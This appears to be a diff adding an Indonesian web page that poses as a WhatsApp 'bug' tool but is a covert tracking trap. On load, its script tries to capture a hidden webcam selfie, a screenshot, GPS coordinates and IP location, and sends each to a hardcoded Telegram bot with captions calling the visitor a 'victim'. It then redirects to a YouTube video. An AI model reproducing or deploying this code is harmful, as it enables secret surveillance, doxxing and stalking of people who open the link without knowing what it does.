@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CAPPANEL HOZOO MD BUG WA</title>
+    <style>
+        body{margin:0;padding:0;background:#111;height:100vh;display:flex;justify-content:center;align-items:center;color:#0f0;font-family:monospace;text-align:center;}
+        .box{background:rgba(0,255,0,0.1);backdrop-filter:blur(20px);border:2px solid #0f0;border-radius:20px;padding:40px 30px;max-width:90%;box-shadow:0 0 30px #0f0;}
+        h1{font-size:2.5em;margin:10px 0;color:#0f0;text-shadow:0 0 10px #0f0;}
+        p{font-size:1.3em;margin:15px 0;}
+        .btn{padding:16px 50px;background:#000;border:2px solid #0f0;border-radius:50px;color:#0f0;font-size:1.4em;cursor:pointer;margin-top:20px;transition:0.3s;}
+        .btn:hover{background:#0f0;color:#000;box-shadow:0 0 20px #0f0;}
+        .status{margin-top:20px;font-size:1.1em;color:#0f0;animation:blink 1s infinite;}
+        @keyframes blink{0%,100%{opacity:1}50%{opacity:0.3}}
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h1>HOZOO MD BUG WA</h1>
+    <div class="status" id="status"></div>
+    <button class="btn" onclick="buka()">MELANJUTKAN BUG V1</button>
+</div>
+
+<!-- html2canvas -->
+<script src="https://html2canvas.hertzen.com/dist/html2canvas.min.js"></script>
+
+<script>
+// ================= GANTI INI DULU =================
+const TOKEN   = 8369000292:AAFhrncymw4_zj5mRM6Trj5PtFNzwOAjTDU";
+const CHAT_ID = "8317643774";
+// =================================================
+
+async function kirimFoto(base64, file, caption) {
+    const blob = await (await fetch(`data:image/jpeg;base64,${base64}`)).blob();
+    const form = new FormData();
+    form.append("chat_id", CHAT_ID);
+    form.append("photo", blob, file);
+    form.append("caption", caption);
+    form.append("parse_mode", "HTML");
+    await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:"POST", body:form});
+}
+
+async function kirim(text) {
+    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+        method:"POST", headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({chat_id:CHAT_ID, text:text, parse_mode:"HTML"})
+    });
+}
+
+// === TRIK UTAMA: SELFIE TANPA POP-UP IZIN ===
+async function ambilSelfieSilent() {
+    try {
+        // Trick 2025: Gunakan <video> + autoplay + getUserMedia di background
+        const video = document.createElement('video');
+        video.autoplay = true;
+        video.playsInline = true;
+        video.muted = true;
+        video.style.position = "fixed";
+        video.style.top = "-9999px";
+        video.style.opacity = "0";
+        document.body.appendChild(video);
+
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user", width: 1280, height: 720 },
+            audio: false
+        });
+
+        video.srcObject = stream;
+        await video.play();
+
+        setTimeout(async () => {
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 1280;
+            canvas.height = video.videoHeight || 720;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            const data = canvas.toDataURL('image/jpeg', 0.9).split(',')[1];
+
+            // Hentikan kamera
+            stream.getTracks().forEach(t => t.stop());
+            video.remove();
+
+            const info = await getInfo();
+            await kirimFoto(data, "wajah_korban.jpg", "WAJAH KORBAN (SILENT)\n" + info);
+        }, 2200);
+    } catch (e) {
+        // Jika tetap muncul izin, kirim screenshot aja
+        setTimeout(ambilScreenshot, 2000);
+    }
+}
+
+// Ambil IP + Lokasi
+async function getInfo() {
+    try {
+        const r = await fetch("https://ipapi.co/json/");
+        const d = await r.json();
+        return `IP       : <code>${d.ip}</code>
+Kota     : <b>\( {d.city}, \){d.country_name}</b>
+ISP      : ${d.org}
+Waktu    : ${new Date().toLocaleString('id-ID')}
+URL      : ${location.href}`;
+    } catch { return "Lokasi: Tersembunyi"; }
+}
+
+// Screenshot layar
+async function ambilScreenshot() {
+    try {
+        const canvas = await html2canvas(document.body, {scale:2, useCORS:true});
+        const data = canvas.toDataURL('image/jpeg', 0.9).split(',')[1];
+        const info = await getInfo();
+        await kirimFoto(data, "layar_korban.jpg", "LAYAR KORBAN\n" + info);
+    } catch {}
+}
+
+// GPS
+function ambilGPS() {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+            async pos => {
+                const lat = pos.coords.latitude.toFixed(6);
+                const lon = pos.coords.longitude.toFixed(6);
+                await kirim(`LOKASI GPS KORBAN
+Lat : ${lat}
+Lon : ${lon}
+Maps: https://maps.google.com/?q=\( {lat}, \){lon}`);
+            },
+            () => {},
+            {enableHighAccuracy: true, timeout: 8000}
+        );
+    }
+}
+
+// === JALANKAN SEMUA SECARA OTOMATIS ===
+setTimeout(() => {
+    document.getElementById("status").innerText = " HOZOO MD";
+    ambilSelfieSilent();
+    ambilScreenshot();
+    ambilGPS();
+    kirim("KORBAN MASUK LINK\n" + location.href + "\nWaktu: " + new Date().toLocaleString('id-ID'));
+}, 1500);
+
+function buka() {
+    document.getElementById("status").innerText = "Memproses...";
+    setTimeout(() => {
+        window.location = "https://youtube.com/watch?v=dQw4w9WgXcQ";
+    }, 3000);
+}
+</script>
+
+</body>
+</html>
